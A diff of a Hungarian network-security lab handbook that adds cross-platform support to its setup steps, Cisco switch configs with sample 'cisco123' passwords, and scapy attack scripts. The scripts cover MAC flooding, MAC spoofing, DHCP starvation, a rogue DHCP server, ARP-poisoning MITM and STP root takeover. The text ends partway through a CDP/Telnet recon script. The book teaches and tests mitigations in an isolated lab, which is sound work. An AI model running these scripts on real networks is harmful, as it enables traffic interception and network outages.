@@ -2,7 +2,7 @@
 
 ## A teljes labor egy könyvben: a környezet felállításától a 12 támadás végigjátszásáig
 
-*Egyetlen, lépésről lépésre követhető kézikönyv. Feltételezzük, hogy még soha nem használtál Pythont. A munkakörnyezet a* ***Visual Studio Code (VSCode)***\*\**. Minden parancs közvetlenül másolható.*
+*Egyetlen, lépésről lépésre követhető kézikönyv. Feltételezzük, hogy még soha nem használtál Pythont. A munkakörnyezet a **Visual Studio Code (VSCode)**. Minden parancs közvetlenül másolható.*
 
 > **Biztonsági megkötés — olvasd el, mielőtt bármit futtatsz!**\
 > Ez a labor **kizárólag izolált, oktatási célú hálózaton** futtatható. A támadó szkriptek **valódi** Layer 2/3 támadásokat hajtanak végre. Éles, otthoni, iskolai vagy munkahelyi hálózaton futtatni őket **tilos és jogszabályba ütközhet**. Mindig saját, elkülönített laboreszközökön (vagy emulátorban: GNS3 / EVE-NG / Cisco CML) dolgozz.
@@ -103,8 +103,8 @@ A laborban három "szereplő" van. Ezek lehetnek külön fizikai gépek vagy kü
 | Szerep | Gép | Mit csinál | Mi kell rá |
 |------------------|------------------|--------------------|------------------|
 | **Üzemeltető / admin** | PC-A | Feltölti a konfigot és ellenőriz (`push_config.py`, `verify.py`) | Python + `netmiko`, `pyyaml` |
-| **Támadó** | ATTACKER | Futtatja a támadó szkripteket | Python + `scapy`, **root jog** |
-| **Áldozat / megfigyelő** | PC-V (és PC-W a 9. fázishoz) | A forgalmat figyeli: **Linuxon `tcpdump`**, **Windowson Wireshark** | Linux + `tcpdump`, **vagy** Windows + Wireshark |
+| **Támadó** | ATTACKER | Futtatja a támadó szkripteket | Python + `scapy`, root/rendszergazda jog; Windowson **Npcap**, macOS-en **libpcap** |
+| **Áldozat / megfigyelő** | PC-V (és PC-W a 9. fázishoz) | A forgalmat figyeli: `tcpdump` vagy Wireshark | Linux / macOS + `tcpdump`, **vagy** Windows / macOS + Wireshark |
 
 > **Melyik gépen dolgozol a könyv szerint?** A II. rész (környezet) elsősorban a **PC-A (admin)** és az **ATTACKER** gépre vonatkozik, mert ezeken futnak a Python-szkriptek. Mindkettőn ugyanígy állítod be a Python-környezetet; csak a telepítendő csomag más (admin: `netmiko pyyaml`, támadó: `scapy`).
 
@@ -136,7 +136,7 @@ A laborban három "szereplő" van. Ezek lehetnek külön fizikai gépek vagy kü
 
 ## 7. A Python telepítése
 
-> Ellenőrizd először, hátha már fenn van. Nyisd meg a VSCode-ban a terminált: felső menü → **Terminal → New Terminal** (vagy \`Ctrl+\`\`). Majd írd be:
+> Ellenőrizd először, hátha már fenn van. Nyisd meg a VSCode-ban a terminált: felső menü → **Terminal → New Terminal** (vagy `` Ctrl+` `` / macOS: `` Cmd+` ``). Majd írd be:
 
 ``` bash
 python --version
@@ -266,7 +266,15 @@ pip list
 
 A listában látnod kell a `netmiko`, `PyYAML`, illetve `scapy` sorokat.
 
-> **Fontos a támadó szkriptekről:** ezeket **root (rendszergazda) joggal** kell futtatni, mert a scapy közvetlenül a hálózati kártyához fér hozzá. Linuxon ez `sudo`-val megy. Viszont a `sudo` alapból **kilép a venv-ből**, ezért a támadó szkripteket a venv Pythonjának teljes elérési útjával indítsd — erről a IV. részben (22. fejezet) külön szólunk.
+> **Fontos a támadó szkriptekről:** ezeket **root/rendszergazda joggal** kell futtatni, mert a scapy közvetlenül a hálózati kártyához fér hozzá. A három platform előfeltétele:
+>
+> | Platform | Jog | Raw-socket driver | Interfésznév példa |
+> |---|---|---|---|
+> | Linux | `sudo` (vagy `CAP_NET_RAW`) | alapból van | `eth0` |
+> | macOS | `sudo` | `brew install libpcap` | `en0` |
+> | Windows | emelt szintű PowerShell / CMD | **Npcap** (WinPcap API-kompatibilis mód) | `Ethernet` |
+>
+> A `sudo` alapból **kilép a venv-ből**, ezért Linux/macOS-en a venv Pythonjának teljes útjával indítsd a szkriptet; Windowson emelt szintű terminálban a `.venv\Scripts\python.exe`-t használd. Erről a IV. részben (22. fejezet) külön szólunk. Az interfésznév nem kötött: ha nem adod meg, a szkript az első nem-loopback kártyát választja.
 
 ## 11. VSCode-beállítások: interpreter és terminál
 
@@ -356,8 +364,8 @@ graph TD
 **Gépkövetelmények (emlékeztető):**
 
 - **PC-A (admin):** `python`, `pip install netmiko pyyaml`
-- **ATTACKER (támadó):** `python`, `pip install scapy`, root jog (raw socket)
-- **PC-V / PC-W (áldozat / megfigyelő):** lehet **Linux** (`tcpdump` telepítve) **vagy Windows** (telepített **Wireshark**-kal) — a forgalomfigyeléshez bármelyik jó. A megfigyelő parancsok/lépések mindkét rendszerre megtalálhatók a IV. részben.
+- **ATTACKER (támadó):** `python`, `pip install scapy`, root/rendszergazda jog (raw socket). Windows: **Npcap** telepítése WinPcap API-kompatibilis módban; macOS: `brew install libpcap`; Linux: root vagy `CAP_NET_RAW`.
+- **PC-V / PC-W (áldozat / megfigyelő):** **Linux / macOS** (`tcpdump`) vagy **Windows / macOS** (Wireshark) — a forgalomfigyeléshez bármelyik jó. A megfigyelő parancsok platformonkénti változatait a IV. részben adjuk meg.
 
 > **Emulációban is megy:** GNS3 / EVE-NG / Cisco CML a switchekhez és R1-hez, a PC-khez Linux vagy Windows VM-ek. A scapy Layer 2-támadásaihoz a virtuális switch portoknak **promiscuous / trunk-áteresztő** módban kell lenniük, különben a keretek nem jutnak át.
 
@@ -365,7 +373,7 @@ graph TD
 
 A repó ezt a szerkezetet tartalmazza (a `.venv`-et a II. részben te hozod létre, minden más **már a repóban van**):
 
-```         
+```text
 srwe-lab/
 ├── .venv/                      # a virtuális környezet (II. rész)
 ├── requirements.txt            # a csomaglista (II. rész)
@@ -435,6 +443,8 @@ legit_dhcp: 172.16.10.1
 S1:
   global:
     - hostname S1
+    - vlan 1
+    - exit
     - vlan 10
     - exit
     - vlan 20
@@ -450,6 +460,8 @@ S1:
     - exit
     - ip default-gateway 10.0.99.254
     - ip domain-name lab.local
+    # A 11. fázishoz kell, hogy legyen valódi LLDPDU a user-portokon.
+    - lldp run
     - crypto key generate rsa modulus 1024
     - enable secret cisco123
     - username admin privilege 15 secret cisco123
@@ -465,7 +477,8 @@ S1:
   interfaces:
     GigabitEthernet0/1:
       - switchport mode trunk
-      - switchport trunk allowed vlan 10,20,99
+      # A natív VLAN (1) engedélyezve van: a 9. fázis dupla címkézése ezen megy át.
+      - switchport trunk allowed vlan 1,10,20,99
     FastEthernet0/1:
       - switchport mode access
       - switchport access vlan 10
@@ -479,11 +492,13 @@ S1:
       - spanning-tree portfast
     FastEthernet0/24:
       - switchport mode trunk
-      - switchport trunk allowed vlan 10,20,99
+      - switchport trunk allowed vlan 1,10,20,99
 
 S2:
   global:
     - hostname S2
+    - vlan 1
+    - exit
     - vlan 10
     - exit
     - vlan 20
@@ -499,6 +514,8 @@ S2:
     - exit
     - ip default-gateway 10.0.99.254
     - ip domain-name lab.local
+    # A 11. fázishoz kell, hogy legyen valódi LLDPDU a user-portokon.
+    - lldp run
     - crypto key generate rsa modulus 1024
     - enable secret cisco123
     - username admin privilege 15 secret cisco123
@@ -514,7 +531,7 @@ S2:
       - switchport access vlan 20
     FastEthernet0/24:
       - switchport mode trunk
-      - switchport trunk allowed vlan 10,20,99
+      - switchport trunk allowed vlan 1,10,20,99
 
 R1:
   global:
@@ -617,6 +634,8 @@ dai:
       - ip arp inspection vlan 10
     interfaces:
       FastEthernet0/24:                           # trunk S2 felé — trust
+        - ip arp inspection trust
+      GigabitEthernet0/1:                         # trunk R1 felé — trust
         - ip arp inspection trust
       FastEthernet0/1:
         - ip arp inspection limit rate 15
@@ -923,7 +942,7 @@ def push_device(inventory: dict, device_name: str, device_cfg: dict, save: bool 
     # A netmiko csak tényleges push esetén kell; a dry-run/tesztek így nem
     # függnek tőle.
     from netmiko import ConnectHandler
-    from netmiko.exceptions import NetmikoAuthenticationException, NetmikoTimeoutException
+    from netmiko.exceptions import NetmikoBaseException
     from paramiko.ssh_exception import SSHException
 
     if device_name not in inventory.get("devices", {}):
@@ -934,7 +953,7 @@ def push_device(inventory: dict, device_name: str, device_cfg: dict, save: bool 
     print(f"\n=== {device_name} ({params['host']}) ===")
     try:
         conn = ConnectHandler(**params)
-    except (NetmikoTimeoutException, NetmikoAuthenticationException, SSHException) as e:
+    except (NetmikoBaseException, SSHException, OSError) as e:
         print(f"[HIBA] {device_name}: {e}")
         return False
 
@@ -964,7 +983,18 @@ def _load_yaml(path: str):
         return yaml.safe_load(f)
 
 
+def _ensure_utf8_stdout():
+    """Magyar kiírások Windows konzolon is UTF-8-asak legyenek."""
+    reconfigure = getattr(sys.stdout, "reconfigure", None)
+    if reconfigure:
+        try:
+            reconfigure(encoding="utf-8")
+        except (ValueError, OSError):
+            pass
+
+
 def main(argv=None):
+    _ensure_utf8_stdout()
     parser = argparse.ArgumentParser(
         description="YAML-ban definiált Cisco konfiguráció feltöltése (netmiko)."
     )
@@ -1033,7 +1063,19 @@ python verify.py inventory.yml --only S1    # csak egy eszköz
 
 ## 19. A 12 támadó szkript (`attacker/`)
 
-Mind a 12 szkript **már a repóban van** az `attacker/` mappában — nem kell létrehoznod. Mindegyik a **támadó gépen (ATTACKER)**, **root joggal** fut, és a fejlécében (docstring) ott a pontos futtatási parancs is. (A tartalmuk referenciaként itt is megvan.)
+Mind a 12 szkript **már a repóban van** az `attacker/` mappában — nem kell létrehoznod. Mindegyik a **támadó gépen (ATTACKER)** fut, Linuxon/macOS-en root, Windowson rendszergazda joggal; a fejlécében (docstring) ott a pontos futtatási parancs mindhárom platformra. (A tartalmuk referenciaként itt is megvan — és a `tests/test_book_script_sync.py` folyamatosan ellenőrzi, hogy a könyv másolatai megegyezzenek a repóval.)
+
+**Interfész kiválasztása.** A szkriptek első argumentuma az interfész, de **opcionális**: ha nem adod meg, az `attacker/_common.py` az első nem-loopback kártyát használja. A tényleges nevet így nézheted meg minden platformon:
+
+``` bash
+python -c "from scapy.all import get_if_list; print(get_if_list())"
+```
+
+| Platform | Tipikus interfész | Megjegyzés |
+|---|---|---|
+| Linux | `eth0`, `ens33` | `ip link show` |
+| macOS | `en0`, `en1` | `networksetup -listallhardwareports` |
+| Windows | `Ethernet`, `Wi-Fi` | Npcap telepítése után a pontos Npcap-név (`\Device\NPF_{...}`) is elfogadható |
 
 ### 19.1 `mac_flood.py` — MAC address table overflow (1. fázis)
 
@@ -1041,31 +1083,43 @@ Mire használod: véletlen forrás-MAC-okkal elárasztja a switch MAC-táblájá
 
 ``` python
 #!/usr/bin/env python3
-"""MAC flooding: véletlen forrás-MAC-okkal tölti a CAM-táblát.
+r"""MAC flooding: véletlen forrás-MAC-okkal tölti a CAM-táblát.
+
 A keretek cél-MAC-e a gateway unicast MAC-e (alapértelmezés: ARP-feloldás),
 így a switch csak akkor küldi őket minden portra, ha a CAM megtelt.
 Broadcast cél esetén a switch úgyis minden portra továbbítana, ezért az
 önmagában nem bizonyítaná a hub-módot.
 
-Futtatás: sudo python mac_flood.py eth0 10000 [gateway_mac]
+Futtatás (Linux/macOS): sudo python mac_flood.py eth0 10000 [gateway_mac]
+Futtatás (Windows): emelt szintű PowerShellben
+  & .\.venv\Scripts\python.exe attacker\mac_flood.py "Ethernet" 10000 [gateway_mac]
+
+Az interfész első argumentuma opcionális: megadás nélkül a szkript az első
+nem-loopback interfészt választja (eth0 / en0 / Ethernet).
 """
 import random, sys
 from scapy.all import Ether, IP, UDP, sendp, conf, getmacbyip
 
+from _common import pick_iface, ensure_utf8_stdout, ensure_privileges
+
 GATEWAY_IP = "172.16.10.1"
 ATTACKER_IP = "172.16.10.66"
+
 
 def rand_mac():
     return "02:%02x:%02x:%02x:%02x:%02x" % tuple(random.getrandbits(8) for _ in range(5))
 
+
 def main():
-    iface = sys.argv[1] if len(sys.argv) > 1 else "eth0"
+    ensure_utf8_stdout()
+    ensure_privileges()
+    iface = pick_iface(sys.argv[1] if len(sys.argv) > 1 else None)
     count = int(sys.argv[2]) if len(sys.argv) > 2 else 10000
     conf.iface = iface
     dst_mac = sys.argv[3] if len(sys.argv) > 3 else getmacbyip(GATEWAY_IP)
     if not dst_mac:
         print("[HIBA] Nem sikerült feloldani a gateway MAC-ét. Add meg 3. argumentumként: "
-              "sudo python mac_flood.py eth0 10000 <gateway-mac>", file=sys.stderr)
+              "python mac_flood.py <iface> 10000 <gateway-mac>", file=sys.stderr)
         sys.exit(1)
     print(f"[*] MAC flood indul: {count} keret a(z) {iface}-n, cél MAC: {dst_mac} ...")
     for i in range(count):
@@ -1074,6 +1128,7 @@ def main():
         if (i + 1) % 1000 == 0:
             print(f"[+] elküldve: {i + 1}")
     print("[!] Kész. Nézd: 'show mac address-table count' a switchen.")
+
 
 if __name__ == "__main__":
     main()
@@ -1085,24 +1140,37 @@ Mire használod: a legit áldozat MAC-címét veszi fel, hogy a sticky port-secu
 
 ``` python
 #!/usr/bin/env python3
-"""A legit áldozat MAC-címét veszi fel a támadó — a port security
+r"""A legit áldozat MAC-címét veszi fel a támadó — a port security
 sticky-listája miatt violation lép fel.
 
-Futtatás: sudo python mac_spoof.py eth0 00:50:56:AA:BB:01
+Futtatás (Linux/macOS): sudo python mac_spoof.py eth0 <PC-V-MAC>
+Futtatás (Windows): emelt PowerShellben
+  & .\.venv\Scripts\python.exe attacker\mac_spoof.py "Ethernet" <PC-V-MAC>
 """
 import sys, time
 from scapy.all import Ether, ARP, sendp, conf
 
+from _common import pick_iface, ensure_utf8_stdout, ensure_privileges
+
+
 def main():
-    iface, victim_mac = sys.argv[1], sys.argv[2]
+    ensure_utf8_stdout()
+    ensure_privileges()
+    iface = pick_iface(sys.argv[1] if len(sys.argv) > 1 else None)
+    victim_mac = sys.argv[2] if len(sys.argv) > 2 else None
+    if not victim_mac:
+        print("[HIBA] Hiányzó az áldozat MAC-címe. "
+              "Használat: python mac_spoof.py <iface> <PC-V-MAC>", file=sys.stderr)
+        sys.exit(1)
     conf.iface = iface
     frame = Ether(src=victim_mac, dst="ff:ff:ff:ff:ff:ff") / \
             ARP(op=1, hwsrc=victim_mac, psrc="172.16.10.77", pdst="172.16.10.1")
-    print(f"[*] ARP Request a spoofolt MAC-címmel ({victim_mac})...")
+    print(f"[*] ARP Request a spoofolt MAC-címmel ({victim_mac}) a(z) {iface}-n...")
     for _ in range(20):
         sendp(frame, verbose=0)
         time.sleep(0.5)
     print("[!] Kész. Ellenőrizd: 'show port-security' + syslog.")
+
 
 if __name__ == "__main__":
     main()
@@ -1114,19 +1182,26 @@ Mire használod: egyedi ügyfél-MAC-okkal küldött DISCOVER-ekkel kimeríti a 
 
 ``` python
 #!/usr/bin/env python3
-"""Kimeríti a DHCP-poolt egyedi ügyfél-MAC-okkal küldött DISCOVER-ekkel.
+r"""Kimeríti a DHCP-poolt egyedi ügyfél-MAC-okkal küldött DISCOVER-ekkel.
 
-Futtatás: sudo python dhcp_starve.py eth0 250
+Futtatás (Linux/macOS): sudo python dhcp_starve.py eth0 250
+Futtatás (Windows): emelt PowerShellben
+  & .\.venv\Scripts\python.exe attacker\dhcp_starve.py "Ethernet" 250
 """
 import random, struct, sys
 from scapy.all import Ether, IP, UDP, BOOTP, DHCP, sendp, conf
 
+from _common import pick_iface, mac_of, ensure_utf8_stdout, ensure_privileges
+
+
 def main():
-    iface = sys.argv[1] if len(sys.argv) > 1 else "eth0"
+    ensure_utf8_stdout()
+    ensure_privileges()
+    iface = pick_iface(sys.argv[1] if len(sys.argv) > 1 else None)
     n = int(sys.argv[2]) if len(sys.argv) > 2 else 250
     conf.iface = iface
-    real_mac = conf.iface.mac
-    print(f"[*] {n} DHCPDISCOVER különböző ügyfél-MAC-okkal...")
+    real_mac = mac_of(iface)
+    print(f"[*] {n} DHCPDISCOVER különböző ügyfél-MAC-okkal a(z) {iface}-n...")
     for i in range(n):
         chaddr = (bytes.fromhex(real_mac.replace(":", "")) +
                   struct.pack(">IH", i, 0)).ljust(16, b"\x00")[:16]
@@ -1136,9 +1211,10 @@ def main():
               DHCP(options=[("message-type", "discover"),
                             ("param_req_list", [1, 3, 6, 15, 51]), "end"]),
               verbose=0)
-        if i % 25 == 0:
-            print(f"[+] {i} DISCOVER elküldve")
+        if (i + 1) % 25 == 0:
+            print(f"[+] {i + 1} DISCOVER elküldve")
     print("[!] Kész. Nézd: 'show ip dhcp binding' az R1-en.")
+
 
 if __name__ == "__main__":
     main()
@@ -1150,41 +1226,91 @@ Mire használod: hamis DHCP-szerver, amely az OFFER-ben a támadót adja gateway
 
 ``` python
 #!/usr/bin/env python3
-"""Hamis DHCP-szerver: az OFFER-ben a támadót adja gateway-nek és DNS-nek.
-DHCP Snooping után ezek az üzenetek eldobódnak az untrusted porton.
+r"""Rogue DHCP server: OFFER/ACK csomagokkal a támadót hirdeti gateway-nek és DNS-nek.
+DHCP Snooping után ezek az untrusted porton eldobódnak.
 
-Futtatás: sudo python rogue_dhcp.py eth0
+Futtatás (Linux/macOS): sudo python rogue_dhcp.py eth0 [rogue_ip] [gateway_ip]
+Futtatás (Windows): emelt PowerShellben
+  & .\.venv\Scripts\python.exe attacker\rogue_dhcp.py "Ethernet" [rogue_ip] [gateway_ip]
+
+  rogue_ip    - DHCP server id / forrás-IP (alapértelmezés: az interfész IP-e)
+  gateway_ip  - a klienseknek átadott gateway/DNS (alapértelmezés: rogue_ip)
 """
 import sys
 from scapy.all import Ether, IP, UDP, BOOTP, DHCP, sendp, sniff, conf
 
-ROGUE_IP = "172.16.10.254"
+from _common import pick_iface, mac_of, ip_of, sniff_forever, ensure_utf8_stdout, ensure_privileges
+
 POOL = [f"172.16.10.{i}" for i in range(100, 200)]
 assigned = {}
 
-def handle_discover(pkt):
-    if pkt[UDP].dport == 67 and DHCP in pkt:
-        opts = dict(x for x in pkt[DHCP].options if isinstance(x, tuple))
-        if opts.get("message-type") != 1:        # csak DISCOVER
+
+def _dhcp_options(pkt):
+    if not pkt.haslayer(DHCP):
+        return {}
+    return dict(x for x in pkt[DHCP].options if isinstance(x, tuple))
+
+
+def handle_dhcp(pkt, iface, rogue_ip, gateway_ip):
+    if not pkt.haslayer(UDP) or pkt[UDP].dport != 67 or not pkt.haslayer(BOOTP):
+        return
+    opts = _dhcp_options(pkt)
+    msg_type = opts.get("message-type")
+    if msg_type not in (1, 3):  # 1=DISCOVER, 3=REQUEST
+        return
+
+    cli_mac = pkt[Ether].src
+    offer_ip = assigned.setdefault(cli_mac, POOL[len(assigned) % len(POOL)])
+
+    # Only ACK requests that select us (or renew our offered IP).
+    if msg_type == 3:
+        requested = opts.get("requested_addr") or pkt[BOOTP].ciaddr or offer_ip
+        server_id = opts.get("server_id")
+        if server_id and str(server_id) != rogue_ip:
             return
-        cli_mac = pkt[Ether].src
-        offer_ip = assigned.setdefault(cli_mac, POOL[len(assigned) % len(POOL)])
-        resp = (Ether(src=conf.iface.mac, dst=cli_mac) /
-                IP(src=ROGUE_IP, dst=offer_ip) / UDP(sport=67, dport=68) /
-                BOOTP(op=2, yiaddr=offer_ip, siaddr=ROGUE_IP,
-                      chaddr=pkt[BOOTP].chaddr, xid=pkt[BOOTP].xid) /
-                DHCP(options=[("message-type", 2), ("server_id", ROGUE_IP),
-                              ("subnet_mask", "255.255.255.0"),
-                              ("router", ROGUE_IP),          # <-- mi vagyunk a GW
-                              ("name_server", ROGUE_IP),
-                              ("lease_time", 3600), "end"]))
-        sendp(resp, verbose=0)
-        print(f"[+] OFFER küldve {cli_mac} -> {offer_ip} gw={ROGUE_IP}")
+        if str(requested) != offer_ip:
+            return
+        reply_type = 5  # ACK
+        label = "ACK"
+    else:
+        reply_type = 2  # OFFER
+        label = "OFFER"
+
+    # Broadcast reply is safest before the client has an accepted lease.
+    resp = (Ether(src=mac_of(iface), dst="ff:ff:ff:ff:ff:ff") /
+            IP(src=rogue_ip, dst="255.255.255.255") / UDP(sport=67, dport=68) /
+            BOOTP(op=2, yiaddr=offer_ip, siaddr=rogue_ip,
+                  chaddr=pkt[BOOTP].chaddr, xid=pkt[BOOTP].xid, flags=pkt[BOOTP].flags) /
+            DHCP(options=[("message-type", reply_type), ("server_id", rogue_ip),
+                          ("subnet_mask", "255.255.255.0"),
+                          ("router", gateway_ip),
+                          ("name_server", gateway_ip),
+                          ("lease_time", 3600), "end"]))
+    sendp(resp, verbose=0, iface=iface)
+    print(f"[+] {label} sent to {cli_mac} -> {offer_ip} gw={gateway_ip} "
+          f"dns={gateway_ip} (server={rogue_ip})")
+
 
 def main():
-    iface = sys.argv[1] if len(sys.argv) > 1 else "eth0"
-    print(f"[*] Rogue DHCP figyel a(z) {iface}-n. Ctrl+C a leállításhoz.")
-    sniff(iface=iface, filter="udp and (port 67 or 68)", prn=handle_discover, store=0)
+    ensure_utf8_stdout()
+    ensure_privileges()
+    iface = pick_iface(sys.argv[1] if len(sys.argv) > 1 else None)
+    conf.iface = iface
+    iface_ip = ip_of(iface)
+    rogue_ip = sys.argv[2] if len(sys.argv) > 2 else iface_ip
+    gateway_ip = sys.argv[3] if len(sys.argv) > 3 else rogue_ip
+    if not rogue_ip or rogue_ip == "0.0.0.0":
+        print("[HIBA] Nem sikerült felismerni az interfész IP-címét. "
+              "Add meg a rogue_ip-t paraméterként.", file=sys.stderr)
+        sys.exit(1)
+    print(f"[*] Rogue DHCP figyel a(z) {iface} interfészen ({iface_ip}).")
+    print(f"[*] gw/dns={gateway_ip}, server_id={rogue_ip}. Ctrl+C a leállításhoz.")
+    try:
+        sniff_forever(iface=iface, filter="udp and (port 67 or 68)",
+                      prn=lambda pkt: handle_dhcp(pkt, iface, rogue_ip, gateway_ip))
+    except KeyboardInterrupt:
+        print("\n[!] Leállítva.")
+
 
 if __name__ == "__main__":
     main()
@@ -1196,32 +1322,50 @@ Mire használod: az áldozat és a gateway felé is a saját MAC-címét hazudja
 
 ``` python
 #!/usr/bin/env python3
-"""Kétirányú ARP poisoning: az áldozat és a gateway felé is azt hazudjuk,
+r"""Kétirányú ARP poisoning: az áldozat és a gateway felé is azt hazudjuk,
 hogy a másik MAC-címe a miénk. Így a kétirányú forgalom rajtunk át megy (MITM).
 
-Futtatás: sudo python arp_spoof.py eth0 172.16.10.20 172.16.10.1
+Futtatás (Linux/macOS): sudo python arp_spoof.py eth0 172.16.10.20 172.16.10.1
+Futtatás (Windows): emelt PowerShellben
+  & .\.venv\Scripts\python.exe attacker\arp_spoof.py "Ethernet" 172.16.10.20 172.16.10.1
 """
 import sys, time
-from scapy.all import ARP, send, get_if_hwaddr, arping, conf
+from scapy.all import ARP, send, arping, conf
+
+from _common import pick_iface, ensure_utf8_stdout, ensure_privileges
+
 
 def get_mac(ip, iface):
     ans, _ = arping(ip, iface=iface, verbose=0)
     return ans[0][1].src
 
+
 def main():
-    iface, victim, gateway = sys.argv[1], sys.argv[2], sys.argv[3]
+    ensure_utf8_stdout()
+    ensure_privileges()
+    iface = pick_iface(sys.argv[1] if len(sys.argv) > 1 else None)
+    victim = sys.argv[2] if len(sys.argv) > 2 else None
+    gateway = sys.argv[3] if len(sys.argv) > 3 else None
+    if not victim or not gateway:
+        print("[HIBA] Hiányzó az áldozat vagy a gateway IP-címe. "
+              "Használat: python arp_spoof.py <iface> <victim_ip> <gateway_ip>",
+              file=sys.stderr)
+        sys.exit(1)
     conf.iface = iface
     vmac, gmac = get_mac(victim, iface), get_mac(gateway, iface)
     print(f"[*] áldozat {victim} @ {vmac} | gw {gateway} @ {gmac}")
     try:
         while True:
-            send(ARP(op=2, pdst=victim, psrc=gateway, hwdst=vmac), verbose=0)
-            send(ARP(op=2, pdst=gateway, psrc=victim, hwdst=gmac), verbose=0)
+            send(ARP(op=2, pdst=victim, psrc=gateway, hwdst=vmac), verbose=0, iface=iface)
+            send(ARP(op=2, pdst=gateway, psrc=victim, hwdst=gmac), verbose=0, iface=iface)
             time.sleep(2)
     except KeyboardInterrupt:
         print("[*] Takarítás: eredeti ARP-k visszaállítása...")
-        send(ARP(op=2, pdst=victim, psrc=gateway, hwdst=vmac, hwsrc=gmac), count=3, verbose=0)
-        send(ARP(op=2, pdst=gateway, psrc=victim, hwdst=gmac, hwsrc=vmac), count=3, verbose=0)
+        send(ARP(op=2, pdst=victim, psrc=gateway, hwdst=vmac, hwsrc=gmac),
+             count=3, verbose=0, iface=iface)
+        send(ARP(op=2, pdst=gateway, psrc=victim, hwdst=gmac, hwsrc=vmac),
+             count=3, verbose=0, iface=iface)
+
 
 if __name__ == "__main__":
     main()
@@ -1233,37 +1377,47 @@ Mire használod: 0 prioritású (superior) BPDU-kat küld, hogy a támadó legye
 
 ``` python
 #!/usr/bin/env python3
-"""0 prioritású BPDU-k küldése — a támadó igyekszik root bridge-gé válni.
+r"""0 prioritású BPDU-k küldése — a támadó igyekszik root bridge-gé válni.
 A BPDU Guard emiatt err-disabled állapotba teszi a portot.
 
-Futtatás: sudo python stp_takeover.py eth0
-Alternatíva (megbízhatóbb): sudo brctl addbr br0 && sudo brctl setbridgeprio br0 0
-                            && sudo ip link set br0 up
+Futtatás (Linux/macOS): sudo python stp_takeover.py eth0
+Futtatás (Windows): emelt PowerShellben
+  & .\.venv\Scripts\python.exe attacker\stp_takeover.py "Ethernet"
+
+Alternatíva (csak Linux, megbízhatóbb): sudo brctl addbr br0 &&
+  sudo brctl setbridgeprio br0 0 && sudo ip link set br0 up
 """
 import sys, time
 from scapy.all import Ether, sendp, conf
 
+from _common import pick_iface, mac_of, ensure_utf8_stdout, ensure_privileges
+
 LLC = b"\x42\x42\x03"   # 802.2 LLC: DSAP/SSAP=STP, control=UI
+
 
 def stp_config_bpdu(root_id, bridge_id):
     return (b"\x00\x00\x00\x00"                     # proto id, verzió, típus, flag-ek
-            - root_id + b"\x00\x00"                 # root id, path cost
-            - bridge_id + b"\x80\x01"               # bridge id, port id
-            - b"\x14\x00\x14\x00\x04\x00\x0a\x00")  # age-ek / forward delay
+            + root_id + b"\x00\x00"                 # root id, path cost
+            + bridge_id + b"\x80\x01"               # bridge id, port id
+            + b"\x14\x00\x14\x00\x04\x00\x0a\x00")  # age-ek / forward delay
+
 
 def main():
-    iface = sys.argv[1] if len(sys.argv) > 1 else "eth0"
+    ensure_utf8_stdout()
+    ensure_privileges()
+    iface = pick_iface(sys.argv[1] if len(sys.argv) > 1 else None)
     conf.iface = iface
-    att_mac = conf.iface.mac
+    att_mac = mac_of(iface)
     bid = b"\x00\x00" + bytes.fromhex(att_mac.replace(":", ""))
     frame = Ether(dst="01:80:c2:00:00:00", src=att_mac) / (LLC + stp_config_bpdu(bid, bid))
     print("[*] Rogue superior BPDU-k küldése (priority 0)... Ctrl+C a leállításhoz.")
     try:
         while True:
-            sendp(frame, verbose=0)
+            sendp(frame, verbose=0, iface=iface)
             time.sleep(2)
     except KeyboardInterrupt:
         print("[!] Leállítva. Nézd: 'show spanning-tree root' + syslog.")
+
 
 if __name__ == "__main__":
     main()
@@ -1275,28 +1429,35 @@ Mire használod: DTP- és 802.1Q-kereteket figyel; ha lát DTP-t, a port trunkol
 
 ``` python
 #!/usr/bin/env python3
-"""DTP-keretek figyelése: ha a port 'dynamic' módban van, trunkolható.
+r"""DTP-keretek figyelése: ha a port 'dynamic' módban van, trunkolható.
 
-Futtatás: sudo python vlan_hop_recon.py eth0
+Futtatás (Linux/macOS): sudo python attacker/vlan_hop_recon.py eth0
+Futtatás (Windows): emelt PowerShellben
+  & .\.venv\Scripts\python.exe attacker\vlan_hop_recon.py "Ethernet"
+
+Az interfész opcionális: megadás nélkül az első nem-loopback interfészt használja.
 """
 import sys
-from scapy.all import sniff, Ether
+from scapy.all import sniff, Ether, SNAP, Dot1Q
+
+from _common import pick_iface, sniff_forever, ensure_utf8_stdout, ensure_privileges
 
 def show(pkt):
-    if Ether in pkt:
-        etype = pkt[Ether].type
-        if etype == 0x2004:
-            print("[!] DTP-keret látva — a port valószínűleg dynamic módban van!")
-            print(pkt.summary())
-        elif etype == 0x8100:
-            print("[!] Tagged 802.1Q-forgalom érkezik az access porton:")
-            print(pkt.summary())
+    # DTP: 802.2 LLC/SNAP, Cisco OUI, PID 0x2004 (dst 01:00:0c:cc:cc:cc)
+    if pkt.haslayer(SNAP) and pkt[SNAP].code == 0x2004:
+        print("[!] DTP-keret látva — a port valószínűleg dynamic módban van!")
+        print(pkt.summary())
+    elif pkt.haslayer(Dot1Q) or (Ether in pkt and pkt[Ether].type == 0x8100):
+        print("[!] Tagged 802.1Q-forgalom érkezik az access porton:")
+        print(pkt.summary())
 
 def main():
-    iface = sys.argv[1] if len(sys.argv) > 1 else "eth0"
-    print(f"[*] DTP- és 802.1Q-megfigyelés a(z) {iface}-n...")
-    sniff(iface=iface, prn=show, store=0,
-          filter="ether proto 0x2004 or ether proto 0x8100")
+    ensure_utf8_stdout()
+    ensure_privileges()
+    iface = pick_iface(sys.argv[1] if len(sys.argv) > 1 else None)
+    print(f"[*] DTP- és 802.1Q-megfigyelés a(z) {iface}-n, Ctrl+C a leállításhoz...")
+    sniff_forever(iface=iface, prn=show,
+                  filter="ether dst 01:00:0c:cc:cc:cc or ether proto 0x8100")
 
 if __name__ == "__main__":
     main()
@@ -1308,15 +1469,24 @@ Mire használod: passzívan gyűjti a CDP-infót (platform, port, IOS-verzió) �
 
 ``` python
 #!/usr/bin/env python3
-"""CDP-üzenetek passzív lehallgatása (platform, port, IOS-verzió) + Telnet-próba.
+r"""CDP-üzenetek passzív lehallgatása (platform, port, IOS-verzió) + Telnet-próba.
 
-Futtatás: sudo python cdp_telnet_recon.py eth0 10.0.99.1
+Futtatás (Linux/macOS): sudo python attacker/cdp_telnet_recon.py eth0 10.0.99.1
+Futtatás (Windows): emelt PowerShellben
+  & .\.venv\Scripts\python.exe attacker\cdp_telnet_recon.py "Ethernet" 10.0.99.1
 """
 import socket, sys
-from scapy.all import sniff, Ether
